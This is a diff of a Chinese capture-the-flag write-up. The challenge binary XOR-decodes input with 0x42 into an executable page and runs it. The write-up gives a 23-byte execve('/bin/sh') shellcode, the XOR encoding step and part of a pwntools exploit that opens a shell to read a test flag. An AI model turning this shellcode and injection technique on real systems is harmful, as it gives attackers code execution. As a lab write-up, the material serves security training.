@@ -1,12 +1,12 @@
 # plugin 题解
 
-这题跟栈溢出没关系，别看到 NX 就条件反射想 ROP。
+提示里写着插件最多 32 字节。看 `main` 后能确认，程序会把输入解码，再跳到这段内存执行。
 
 ![checksec](images/01-checksec.png)
 
 *图 1*
 
-跑起来是这样：
+启动后会等我们输入插件：
 
 ```
 插件加载器 v1.0
@@ -16,16 +16,16 @@ github.com/laozhang/plugin-loader
 请粘贴插件（已编码，max 32 bytes）：
 ```
 
-随便发几个字节（比如 `nop; ret`），它回你：
+输入 `nop; ret`，程序返回：
 
 ```
 已解码 3 字节，正在执行...
 执行完毕。
 ```
 
-一句话：它把你发的东西解码之后直接执行。注意是「已解码」——输入要先编码。
+提示里的「已解码」很关键：发送的字节会先变换，再被执行。
 
-`main` 就三件事，gdb 里从函数头看下去：
+在 gdb 里看 `main`，先申请一页内存，再从 stdin 读入数据：
 
 ![mmap](images/02-mmap.png)
 
@@ -37,9 +37,9 @@ github.com/laozhang/plugin-loader
 
 *图 3：Ghidra 里 main（`FUN_004011b9`），mmap → read → xor 0x42 → `(*__buf)()`*
 
-所以它不是“有漏洞”，是本来就打算执行你的字节。NX 保护的是栈和堆，`mmap(PROT_EXEC)` 申请的内存不受影响。
+虽然栈和堆开着 NX，程序申请的这页内存却是 RWX；最后的间接调用会直接跳到它。
 
-限制有两个。一是输入要编码：`read` 之后程序对每个字节做了一次 `xor 0x42`：
+输入还要先做编码。`read` 之后，程序逐字节异或 `0x42`：
 
 ```
 pwndbg> x/4i 0x401292
@@ -49,13 +49,13 @@ pwndbg> x/4i 0x401292
    0x40129e:	add    DWORD PTR [rbp-0x4],0x1
 ```
 
-发原始 shellcode 进去，执行的是异或过的乱码，所以要先 `xor(sc, 0x42)`，长度不变。二是最多 32 字节：`shellcraft.sh()` 在 amd64 上是 48 字节，发过去只会进去前 32 字节，后面被截断，跑到一半就 SIGSEGV。
+所以发送前把 shellcode 也异或 `0x42`，程序解码后就还原成原始指令。长度上限是 32 字节；pwntools 的 `shellcraft.sh()` 有 48 字节，后半段收不到，执行时会崩。
 
 ![truncated](images/04-truncated.png)
 
 *图 4：48 字节的 shellcraft 被截断*
 
-于是手写一段最短的 `execve("/bin/sh", NULL, NULL)`：
+换成 23 字节的 `execve("/bin/sh", NULL, NULL)`：
 
 ```python
 shellcode = (
@@ -72,24 +72,9 @@ shellcode = (
 )
 ```
 
-反汇编：
+`push rsp; pop rdi` 让 `rdi` 指向栈上的 `//bin/sh`，比 `mov rdi, rsp` 少一个字节，刚好把 shellcode 压进 32 字节限制。
 
-```asm
-0:  48 31 f6                xor    rsi, rsi
-3:  56                      push   rsi
-4:  48 bf 2f 62 69 6e 2f 2f 73 68   movabs rdi, 0x68732f2f6e69622f
-e:  57                      push   rdi
-f:  54                      push   rsp
-10: 5f                      pop    rdi
-11: 6a 3b                   push   0x3b
-13: 58                      pop    rax
-14: 99                      cdq
-15: 0f 05                   syscall
-```
-
-`xor rsi, rsi` 把 argv 清成 NULL；`push rsi` 补上字符串结尾的 0；`movabs rdi` 把 `//bin/sh` 写进寄存器；`push rdi` / `push rsp` / `pop rdi` 让 rdi 指向栈上的字符串；`push 0x3b` / `pop rax` 把调用号设成 59；`cdq` 把 rdx 清 0；最后 `syscall`。`push rsp; pop rdi` 就是 `mov rdi, rsp`，但少一个字节——23 和 24 的区别就在这。
-
-exp 就是把这 23 字节异或 0x42 发过去：
+exp 里用同一段 23 字节 shellcode，发送前异或 `0x42`：
 
 ```python
 #!/usr/bin/env python3
@@ -119,7 +104,7 @@ p.sendline(b'cat /flag')
 print(p.recvall(timeout=3).decode(errors='replace'), end='')
 ```
 
-跑一下：
+本地运行结果：
 
 ```
 $ python3 solve.py
@@ -132,4 +117,3 @@ flag{local_test_flag}
 
 *图 5：23 字节版本跑通*
 
-拿到 shell 之后 `cat /flag` 就行，用不着 ROP。
